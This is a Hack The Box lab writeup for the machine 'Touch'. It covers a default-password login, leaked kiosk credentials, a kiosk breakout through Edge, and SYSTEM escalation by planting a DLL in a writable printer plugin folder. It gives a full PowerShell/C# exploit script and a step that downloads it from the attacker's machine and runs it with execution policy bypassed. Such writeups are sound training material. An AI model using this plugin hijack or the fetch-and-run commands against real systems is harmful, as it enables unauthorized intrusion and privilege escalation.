@@ -1,0 +1,424 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Touch (HTB Machines) | Ha1qal</title>
+<meta name="description" content="Breaking out of an RDP kiosk and hijacking a printer plugin to reach SYSTEM.">
+<meta name="theme-color" content="#0d111c">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://ha1qal.github.io/portfolio/writeups/htb-touch/">
+<meta property="og:type" content="article"><meta property="og:title" content="Touch (HTB Machines) | Ha1qal"><meta property="og:description" content="Breaking out of an RDP kiosk and hijacking a printer plugin to reach SYSTEM."><meta property="og:image" content="https://ha1qal.github.io/portfolio/assets/og.jpg"><meta property="og:url" content="https://ha1qal.github.io/portfolio/writeups/htb-touch/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="/portfolio/assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="/portfolio/assets/zen-maru-700.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/portfolio/assets/site.2d4c7321.css">
+<link rel="alternate" type="application/rss+xml" title="Ha1qal" href="/portfolio/feed.xml">
+<script src="/portfolio/assets/site.4e677d00.js" defer></script>
+<script type="speculationrules">{"prefetch":[{"where":{"href_matches":"/portfolio/*/"},"eagerness":"moderate"}]}</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><nav aria-label="Main"><a class="brand" href="/portfolio/"><img src="/portfolio/assets/icon.svg" width="26" height="26" alt="">Ha1qal</a><a href="/portfolio/writeups/" aria-current="page">Writeups</a><a href="/portfolio/notes/">Notes</a><a href="/portfolio/about/">About</a></nav></header>
+<main id="main">
+<article class="wide"><header><p class="meta"><a href="/portfolio/writeups/#machines">HTB Machines</a></p><h1>Touch</h1><p class="lede">Breaking out of an RDP kiosk and hijacking a printer plugin to reach SYSTEM.</p><p class="meta">Pentest<i></i><time datetime="2026-10-24">24 Oct 2026</time><i></i>5 min read</p></header>
+<details class="toc"><summary>On this page</summary><nav aria-label="On this page"><ol><li><a href="#1-recon-the-machine">1. Recon the Machine</a></li><li><a href="#2-log-in-to-nexion-devicehub">2. Log In to Nexion DeviceHub</a></li><li><a href="#3-connect-through-rdp">3. Connect Through RDP</a></li><li><a href="#4-break-out-of-the-kiosk">4. Break Out of the Kiosk</a></li><li><a href="#5-get-the-user-flag">5. Get the User Flag</a></li><li><a href="#6-open-a-real-command-prompt">6. Open a Real Command Prompt</a></li><li><a href="#privilege-escalation">Privilege Escalation</a></li><li><a href="#7-check-group-membership">7. Check Group Membership</a></li><li><a href="#8-inspect-the-nexion-printer-installation">8. Inspect the Nexion Printer Installation</a></li><li><a href="#9-understand-the-plugin-loader">9. Understand the Plugin Loader</a></li><li><a href="#10-start-a-simple-http-server-on-kali">10. Start a Simple HTTP Server on Kali</a></li><li><a href="#11-run-the-privilege-escalation">11. Run the Privilege Escalation</a></li><li><a href="#why-the-privilege-escalation-works">Why the Privilege Escalation Works</a></li><li><a href="#full-attack-chain">Full Attack Chain</a></li><li><a href="#flags">Flags</a></li><li><a href="#final-notes">Final Notes</a></li></ol></nav></details><div class="prose">
+<blockquote>
+<p><strong>Scope:</strong> Authorized Hack The Box machine<br><strong>Target:</strong> <code>10.129.87.49</code><br><strong>Hostname:</strong> <code>KIOSK-042</code></p>
+</blockquote>
+<p>This writeup shows the clean solve path for <strong>Touch</strong>, including initial recon, DeviceHub access, kiosk breakout, local shell access, and privilege escalation to <code>NT AUTHORITY\SYSTEM</code>.</p>
+<hr>
+<h2 id="1-recon-the-machine"><a href="#1-recon-the-machine">1. Recon the Machine</a></h2>
+<p>Start by scanning all TCP ports:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>TARGET=10.129.87.49
+
+nmap <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-p-</span> <span class="hljs-attr">--min-rate</span> 4000 <span class="hljs-string">&quot;<span class="hljs-variable">$TARGET</span>&quot;</span></code></pre></div>
+<p>The important ports are:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>135   RPC
+3389  RDP
+5985  WinRM
+8443  HTTP - Nexion DeviceHub</code></pre></div>
+<p>Enumerate those services:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nmap <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-sC</span> <span class="hljs-attr">-sV</span> <span class="hljs-attr">-p135</span>,3389,5985,8443 <span class="hljs-string">&quot;<span class="hljs-variable">$TARGET</span>&quot;</span></code></pre></div>
+<p>Port <code>8443</code> is <strong>HTTP</strong>, not HTTPS.</p>
+<p>Check the DeviceHub status endpoint:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-s</span> http://10.129.87.49:8443/api/status | jq</code></pre></div>
+<p>Example output:</p>
+<div class="code"><div class="bar"><span>json</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-punctuation">{</span>
+  <span class="hljs-attr">&quot;device&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;Nexion DeviceHub DH-100&quot;</span><span class="hljs-punctuation">,</span>
+  <span class="hljs-attr">&quot;serial&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;NX-DH-2024-B7042&quot;</span><span class="hljs-punctuation">,</span>
+  <span class="hljs-attr">&quot;firmware&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;1.4.2&quot;</span><span class="hljs-punctuation">,</span>
+  <span class="hljs-attr">&quot;status&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;online&quot;</span>
+<span class="hljs-punctuation">}</span></code></pre></div>
+<p>The important value is:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>NX-DH-2024-B7042</code></pre></div>
+<p>The login page hints that the default password is the device serial number.</p>
+<hr>
+<h2 id="2-log-in-to-nexion-devicehub"><a href="#2-log-in-to-nexion-devicehub">2. Log In to Nexion DeviceHub</a></h2>
+<p>Use the serial number as the password:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-i</span> \
+  <span class="hljs-attr">-c</span> cookies.txt \
+  <span class="hljs-attr">-d</span> <span class="hljs-string">&#x27;password=NX-DH-2024-B7042&#x27;</span> \
+  http://10.129.87.49:8443/login</code></pre></div>
+<p>A successful login gives a session cookie.</p>
+<p>Download the dashboard:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-s</span> \
+  <span class="hljs-attr">-b</span> cookies.txt \
+  http://10.129.87.49:8443/dashboard \
+  | <span class="hljs-built_in">tee</span> dashboard.html</code></pre></div>
+<p>Search it for credentials:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>grep <span class="hljs-attr">-Ei</span> <span class="hljs-string">&#x27;user|pass|credential|kiosk&#x27;</span> dashboard.html</code></pre></div>
+<p>The dashboard leaks Windows credentials:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Username: KioskUser
+Password: K!0sk2026#</code></pre></div>
+<p>So we have:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>KIOSK-042\KioskUser
+K!0sk2026#</code></pre></div>
+<hr>
+<h2 id="3-connect-through-rdp"><a href="#3-connect-through-rdp">3. Connect Through RDP</a></h2>
+<p>Normal TLS RDP was unreliable, but legacy RDP security worked:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>xfreerdp \
+  /v:10.129.87.49 \
+  /u:<span class="hljs-string">&#x27;KIOSK-042\KioskUser&#x27;</span> \
+  /p:<span class="hljs-string">&#x27;K!0sk2026#&#x27;</span> \
+  /sec:rdp \
+  /cert:ignore \
+  /w:1280 \
+  /h:800</code></pre></div>
+<p>After logging in, you land inside the airline kiosk application.</p>
+<p>The desktop is locked down, so the next goal is to break out of the kiosk.</p>
+<hr>
+<h2 id="4-break-out-of-the-kiosk"><a href="#4-break-out-of-the-kiosk">4. Break Out of the Kiosk</a></h2>
+<p>The intended breakout is to deliberately disable the scanner.</p>
+<p>Using the authenticated DeviceHub cookie from Kali:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-s</span> \
+  <span class="hljs-attr">-b</span> cookies.txt \
+  <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;Content-Type: application/json&#x27;</span> \
+  <span class="hljs-attr">-d</span> <span class="hljs-string">&#x27;{&quot;powered&quot;:false}&#x27;</span> \
+  http://10.129.87.49:8443/api/scanner/power</code></pre></div>
+<p>Expected response:</p>
+<div class="code"><div class="bar"><span>json</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;success&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-literal"><span class="hljs-keyword">true</span></span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;powered&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-literal"><span class="hljs-keyword">false</span></span><span class="hljs-punctuation">}</span></code></pre></div>
+<p>Return to the RDP kiosk and try to use the passport scanner.</p>
+<p>Because the scanner is offline, the kiosk shows an error with a troubleshooting/support link.</p>
+<p>Click the support link.</p>
+<p>It opens Microsoft Edge outside the kiosk at approximately:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>https://support.nexionsystems.com/docreader/troubleshoot</code></pre></div>
+<p>This is the kiosk breakout.</p>
+<hr>
+<h2 id="5-get-the-user-flag"><a href="#5-get-the-user-flag">5. Get the User Flag</a></h2>
+<p>In Edge, navigate to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>file:///C:/Users/KioskUser/Desktop/user.txt</code></pre></div>
+<p>The user flag on this instance was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[REDACTED]</code></pre></div>
+<hr>
+<h2 id="6-open-a-real-command-prompt"><a href="#6-open-a-real-command-prompt">6. Open a Real Command Prompt</a></h2>
+<p>Inside Edge, press:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Ctrl + O</code></pre></div>
+<p>This opens a normal Windows file dialog.</p>
+<p>Use it to launch:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\Windows\System32\cmd.exe</code></pre></div>
+<p>Now confirm your identity:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>whoami</code></pre></div>
+<p>Expected:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>kiosk-042\kioskuser</code></pre></div>
+<p>At this point we have a real local Windows shell.</p>
+<hr>
+<h2 id="privilege-escalation"><a href="#privilege-escalation">Privilege Escalation</a></h2>
+<h2 id="7-check-group-membership"><a href="#7-check-group-membership">7. Check Group Membership</a></h2>
+<p>Run:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>whoami /groups</code></pre></div>
+<p>The important group is:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>KIOSK-042\Printer Administrators</code></pre></div>
+<p>This is <strong>not</strong> the built-in Windows Administrators group.</p>
+<p>It is a custom local group.</p>
+<hr>
+<h2 id="8-inspect-the-nexion-printer-installation"><a href="#8-inspect-the-nexion-printer-installation">8. Inspect the Nexion Printer Installation</a></h2>
+<p>Check the printer directory:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">dir</span> &quot;C:\Program Files\Nexion Systems\Printer\publish&quot;</code></pre></div>
+<p>Important files:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>NexionPrinter.exe
+NexionPrinter.dll
+plugins\</code></pre></div>
+<p>Check the ACL on the plugin directory:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>icacls &quot;C:\Program Files\Nexion Systems\Printer\publish\plugins&quot;</code></pre></div>
+<p>The important permission is:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>KIOSK-042\Printer Administrators:(OI)(CI)(M)</code></pre></div>
+<p><code>M</code> means <strong>Modify</strong>.</p>
+<p>Because <code>KioskUser</code> belongs to <code>Printer Administrators</code>, we can write DLLs into the plugin directory.</p>
+<p>Confirm this with a harmless test:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">echo</span> TEST&gt;&quot;C:\Program Files\Nexion Systems\Printer\publish\plugins\test.txt&quot;</code></pre></div>
+<p>Read it:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">type</span> &quot;C:\Program Files\Nexion Systems\Printer\publish\plugins\test.txt&quot;</code></pre></div>
+<p>Delete it:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">del</span> &quot;C:\Program Files\Nexion Systems\Printer\publish\plugins\test.txt&quot;</code></pre></div>
+<p>If all three commands work, the directory is writable.</p>
+<hr>
+<h2 id="9-understand-the-plugin-loader"><a href="#9-understand-the-plugin-loader">9. Understand the Plugin Loader</a></h2>
+<p><code>NexionPrinter.dll</code> contains a plugin loader.</p>
+<p>Its logic is approximately:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>pluginDir = AppContext.BaseDirectory + &quot;\plugins&quot;
+
+find every *.dll
+    Assembly.LoadFrom(dll)
+
+for every exported class:
+    if the class contains a method called &quot;Initialize&quot;:
+        create an instance
+        call Initialize()</code></pre></div>
+<p>There is no signature check and no special interface requirement.</p>
+<p>A valid plugin only needs something like:</p>
+<div class="code"><div class="bar"><span>csharp</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title">Anything</span>
+{
+    <span class="hljs-function"><span class="hljs-keyword">public</span> <span class="hljs-keyword">void</span> <span class="hljs-title">Initialize</span>()</span>
+    {
+        <span class="hljs-comment">// our code runs here</span>
+    }
+}</code></pre></div>
+<p>The printer process also monitors:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\ProgramData\Nexion\printer-restart.trigger</code></pre></div>
+<p>When that file appears, the process reloads plugins.</p>
+<p>The important chain is therefore:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>KioskUser
+    ↓
+Printer Administrators
+    ↓
+Writable NexionPrinter plugin directory
+    ↓
+Drop malicious DLL
+    ↓
+Create printer-restart.trigger
+    ↓
+NexionPrinter loads the DLL
+    ↓
+Initialize() executes as NT AUTHORITY\SYSTEM</code></pre></div>
+<hr>
+<h2 id="10-start-a-simple-http-server-on-kali"><a href="#10-start-a-simple-http-server-on-kali">10. Start a Simple HTTP Server on Kali</a></h2>
+<p>Find your HTB VPN address:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ip addr show tun0</code></pre></div>
+<p>In this solve, the Kali/WSL VPN IP was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>10.10.14.38</code></pre></div>
+<p>Create a working directory:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">mkdir</span> <span class="hljs-attr">-p</span> /tmp/touch
+<span class="hljs-built_in">cd</span> /tmp/touch</code></pre></div>
+<p>Create the PowerShell exploit:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">cat</span> &gt; /tmp/touch/pwn.ps1 &lt;&lt;<span class="hljs-string">&#x27;EOF&#x27;</span>
+<span class="hljs-variable">$ErrorActionPreference</span>=<span class="hljs-string">&#x27;Stop&#x27;</span>
+
+<span class="hljs-variable">$pluginDir</span>=<span class="hljs-string">&#x27;C:\Program Files\Nexion Systems\Printer\publish\plugins&#x27;</span>
+<span class="hljs-variable">$trigger</span>=<span class="hljs-string">&#x27;C:\ProgramData\Nexion\printer-restart.trigger&#x27;</span>
+
+<span class="hljs-variable">$dll</span>=<span class="hljs-string">&quot;<span class="hljs-variable">$env</span>:USERPROFILE\Downloads\TouchRoot.dll&quot;</span>
+<span class="hljs-variable">$dest</span>=Join-Path <span class="hljs-variable">$pluginDir</span> <span class="hljs-string">&#x27;TouchRoot.dll&#x27;</span>
+
+<span class="hljs-variable">$proof</span>=<span class="hljs-string">&#x27;C:\ProgramData\Nexion\touch-root.txt&#x27;</span>
+
+Remove-Item <span class="hljs-variable">$dll</span> <span class="hljs-attr">-Force</span> <span class="hljs-attr">-ErrorAction</span> SilentlyContinue
+Remove-Item <span class="hljs-variable">$dest</span> <span class="hljs-attr">-Force</span> <span class="hljs-attr">-ErrorAction</span> SilentlyContinue
+Remove-Item <span class="hljs-variable">$proof</span> <span class="hljs-attr">-Force</span> <span class="hljs-attr">-ErrorAction</span> SilentlyContinue
+
+<span class="hljs-variable">$src</span>=@<span class="hljs-string">&#x27;
+using System;
+using System.IO;
+using System.Diagnostics;
+using System.Security.Principal;
+
+public class TouchRoot
+{
+    public void Initialize()
+    {
+        try
+        {
+            string identity = WindowsIdentity.GetCurrent().Name;
+
+            string root =
+                @&quot;C:\Users\Administrator\Desktop\root.txt&quot;;
+
+            string result =
+                &quot;PLUGIN_EXECUTED=YES\r\n&quot; +
+                &quot;IDENTITY=&quot; + identity + &quot;\r\n&quot; +
+                &quot;PID=&quot; +
+                Process.GetCurrentProcess().Id +
+                &quot;\r\n&quot; +
+                &quot;PROCESS=&quot; +
+                Process.GetCurrentProcess().ProcessName +
+                &quot;\r\n&quot;;
+
+            if (File.Exists(root))
+            {
+                result +=
+                    &quot;ROOT_PATH=&quot; + root + &quot;\r\n&quot; +
+                    &quot;ROOT_FLAG=&quot; +
+                    File.ReadAllText(root).Trim() +
+                    &quot;\r\n&quot;;
+            }
+            else
+            {
+                result += &quot;ROOT_FLAG=NOT_FOUND\r\n&quot;;
+            }
+
+            File.WriteAllText(
+                @&quot;C:\ProgramData\Nexion\touch-root.txt&quot;,
+                result
+            );
+        }
+        catch(Exception ex)
+        {
+            File.WriteAllText(
+                @&quot;C:\ProgramData\Nexion\touch-root.txt&quot;,
+                &quot;ERROR=&quot; + ex.ToString()
+            );
+        }
+    }
+}
+&#x27;</span>@
+
+Write-Host <span class="hljs-string">&quot;[*] Compiling plugin...&quot;</span>
+
+Add-Type `
+    <span class="hljs-attr">-TypeDefinition</span> <span class="hljs-variable">$src</span> `
+    <span class="hljs-attr">-Language</span> CSharp `
+    <span class="hljs-attr">-OutputAssembly</span> <span class="hljs-variable">$dll</span> `
+    <span class="hljs-attr">-OutputType</span> Library
+
+Write-Host <span class="hljs-string">&quot;[+] Compiled: <span class="hljs-variable">$dll</span>&quot;</span>
+
+Write-Host <span class="hljs-string">&quot;[*] Copying plugin...&quot;</span>
+
+Copy-Item <span class="hljs-variable">$dll</span> <span class="hljs-variable">$dest</span> <span class="hljs-attr">-Force</span>
+
+Write-Host <span class="hljs-string">&quot;[+] Plugin copied:&quot;</span>
+Write-Host <span class="hljs-string">&quot;    <span class="hljs-variable">$dest</span>&quot;</span>
+
+Write-Host <span class="hljs-string">&quot;[*] Creating reload trigger...&quot;</span>
+
+<span class="hljs-string">&#x27;reload&#x27;</span> | Set-Content <span class="hljs-variable">$trigger</span> <span class="hljs-attr">-Force</span>
+
+Write-Host <span class="hljs-string">&quot;[+] Trigger created.&quot;</span>
+
+Write-Host <span class="hljs-string">&quot;[*] Waiting for privileged plugin execution...&quot;</span>
+
+<span class="hljs-keyword">for</span>(<span class="hljs-variable">$i</span>=0;<span class="hljs-variable">$i</span> <span class="hljs-attr">-lt</span> 15;<span class="hljs-variable">$i</span>++)
+{
+    <span class="hljs-keyword">if</span>(Test-Path <span class="hljs-variable">$proof</span>)
+    {
+        <span class="hljs-built_in">break</span>
+    }
+
+    Start-Sleep <span class="hljs-attr">-Seconds</span> 1
+}
+
+Write-Host <span class="hljs-string">&quot;&quot;</span>
+
+<span class="hljs-keyword">if</span>(Test-Path <span class="hljs-variable">$proof</span>)
+{
+    Write-Host <span class="hljs-string">&quot;[+] SUCCESS&quot;</span>
+    Write-Host <span class="hljs-string">&quot;&quot;</span>
+    Get-Content <span class="hljs-variable">$proof</span>
+}
+<span class="hljs-keyword">else</span>
+{
+    Write-Host <span class="hljs-string">&quot;[-] Plugin did not create proof file.&quot;</span>
+}
+EOF</code></pre></div>
+<p>Start the HTTP server:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">cd</span> /tmp/touch
+
+python3 <span class="hljs-attr">-m</span> http.server 8001 \
+  <span class="hljs-attr">--bind</span> 10.10.14.38</code></pre></div>
+<p>Keep this terminal running.</p>
+<hr>
+<h2 id="11-run-the-privilege-escalation"><a href="#11-run-the-privilege-escalation">11. Run the Privilege Escalation</a></h2>
+<p>Inside the Windows CMD shell, download the script:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl http://<span class="hljs-number">10</span>.<span class="hljs-number">10</span>.<span class="hljs-number">14</span>.<span class="hljs-number">38</span>:<span class="hljs-number">8001</span>/pwn.ps1 -o pwn.ps1</code></pre></div>
+<p>Execute it:</p>
+<div class="code"><div class="bar"><span>cmd</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>powershell -ep bypass -f pwn.ps1</code></pre></div>
+<p>Expected output:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[*] Compiling plugin...
+[+] Compiled
+
+[*] Copying plugin...
+[+] Plugin copied
+
+[*] Creating reload trigger...
+[+] Trigger created
+
+[*] Waiting for privileged plugin execution...
+
+[+] SUCCESS
+
+PLUGIN_EXECUTED=YES
+IDENTITY=NT AUTHORITY\SYSTEM
+PID=2076
+PROCESS=NexionPrinter
+ROOT_PATH=C:\Users\Administrator\Desktop\root.txt
+ROOT_FLAG=[REDACTED]</code></pre></div>
+<p>This proves our DLL was executed by <code>NexionPrinter</code> as:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>NT AUTHORITY\SYSTEM</code></pre></div>
+<p>The root flag on this instance was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[REDACTED]</code></pre></div>
+<hr>
+<h2 id="why-the-privilege-escalation-works"><a href="#why-the-privilege-escalation-works">Why the Privilege Escalation Works</a></h2>
+<p>The vulnerability is simple once you understand the design.</p>
+<p><code>NexionPrinter.exe</code> is a privileged application that trusts DLLs inside:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\Program Files\Nexion Systems\Printer\publish\plugins</code></pre></div>
+<p>The problem is that the low-privileged <code>KioskUser</code> belongs to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Printer Administrators</code></pre></div>
+<p>and that group has permission to modify the plugin folder.</p>
+<p>So we can place our own DLL there.</p>
+<p>The printer process later sees:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\ProgramData\Nexion\printer-restart.trigger</code></pre></div>
+<p>and reloads all plugins.</p>
+<p>Our DLL contains:</p>
+<div class="code"><div class="bar"><span>csharp</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-function"><span class="hljs-keyword">public</span> <span class="hljs-keyword">void</span> <span class="hljs-title">Initialize</span>()</span></code></pre></div>
+<p>so <code>NexionPrinter</code> loads the DLL and executes the method.</p>
+<p>Because the printer process runs with SYSTEM privileges, our code also runs as:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>NT AUTHORITY\SYSTEM</code></pre></div>
+<p>That allows us to read:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\Users\Administrator\Desktop\root.txt</code></pre></div>
+<hr>
+<h2 id="full-attack-chain"><a href="#full-attack-chain">Full Attack Chain</a></h2>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Port 8443
+   ↓
+/api/status leaks device serial
+   ↓
+Serial is DeviceHub default password
+   ↓
+DeviceHub dashboard leaks KioskUser password
+   ↓
+RDP as KioskUser
+   ↓
+Turn scanner off
+   ↓
+Scanner error exposes support hyperlink
+   ↓
+Edge breakout
+   ↓
+Ctrl+O → cmd.exe
+   ↓
+KioskUser is Printer Administrators
+   ↓
+Printer Administrators can modify NexionPrinter\plugins
+   ↓
+NexionPrinter automatically loads arbitrary DLLs
+   ↓
+Create printer-restart.trigger
+   ↓
+DLL Initialize() executes as SYSTEM
+   ↓
+Read root.txt</code></pre></div>
+<hr>
+<h2 id="flags"><a href="#flags">Flags</a></h2>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>user.txt
+[REDACTED]</code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>root.txt
+[REDACTED]</code></pre></div>
+<hr>
+<h2 id="final-notes"><a href="#final-notes">Final Notes</a></h2>
+<p>During the solve, MySQL enumeration revealed application credentials and was useful for understanding the box, but <strong>MySQL is not required for the final root path</strong>.</p>
+<p>The clean privilege-escalation path is the <strong>NexionPrinter plugin hijack</strong>.</p>
+</div>
+<nav class="pager" aria-label="More from this section"><a href="/portfolio/writeups/htb-layover/"><small>Previous</small>Layover</a><a href="/portfolio/writeups/htb-codeparttwo/"><small>Next</small>CodePartTwo</a></nav></article>
+</main>
+<footer><p>Raja Haiqal</p><p><a href="https://github.com/Ha1qal">GitHub</a><a href="https://www.linkedin.com/in/raja-haiqal">LinkedIn</a><a href="/portfolio/feed.xml">RSS</a></p></footer>
+</body>
+</html>
